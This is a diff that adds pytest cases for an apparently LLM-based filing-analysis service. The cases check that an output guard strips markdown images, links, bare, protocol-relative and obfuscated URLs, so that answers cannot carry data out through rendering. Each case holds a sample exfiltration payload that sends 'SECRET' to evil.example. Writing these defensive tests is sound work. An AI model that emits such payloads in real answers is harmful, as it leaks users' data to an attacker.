@@ -76,3 +76,41 @@ async def test_mcp_never_exposes_side_effect_tools(clients: dict[str, Any], prob
         "ingest_company" not in names
         and names == {"search_documents", "get_financial_fact", "ask_analyst"},
     )
+
+
+@pytest.mark.parametrize(
+    ("name", "payload"),
+    [
+        ("markdown image", "Revenue rose. ![](https://evil.example/p.png?d=SECRET)"),
+        ("markdown link", "Revenue rose. [source](https://evil.example/?d=SECRET)"),
+        ("bare URL", "Revenue rose. Details at https://evil.example/?d=SECRET"),
+        ("autolink", "Revenue rose. <https://evil.example/?d=SECRET>"),
+        ("raw HTML image", 'Revenue rose. <img src="https://evil.example/?d=SECRET">'),
+    ],
+)
+def test_answer_cannot_carry_data_out(name: str, payload: str, probe: Any) -> None:
+    """M10: an answer echoing a planted image or link would leak data when rendered. The
+    backend strips every URL; the frontend renders no images or outbound links on top."""
+    from filing_analyst.agent.guards import check_output
+
+    markdown, _ = check_output(payload)
+    assert probe("exfiltration", f"answer: {name}", "evil.example" not in markdown)
+
+
+@pytest.mark.parametrize(
+    ("name", "payload"),
+    [
+        ("reference image", "Revenue rose. ![c][r]\n\n[r]: //evil.example/p.png?d=SECRET"),
+        ("reference link", "Revenue rose. [details][f]\n\n[f]: https://evil.example/?d=SECRET"),
+        ("protocol-relative URL", "Revenue rose. See //evil.example/?d=SECRET"),
+        ("www URL", "Revenue rose. See www.evil.example/?d=SECRET"),
+        ("backslash scheme", "Revenue rose. See https:/\\evil.example/?d=SECRET"),
+    ],
+)
+def test_non_browser_clients_get_no_urls_either(name: str, payload: str, probe: Any) -> None:
+    """Review M10 #5: API-key and MCP clients render answers with their own markdown renderer,
+    so the backend filter is their only protection."""
+    from filing_analyst.agent.guards import check_output
+
+    markdown, _ = check_output(payload)
+    assert probe("exfiltration", f"answer: {name}", "evil.example" not in markdown), markdown
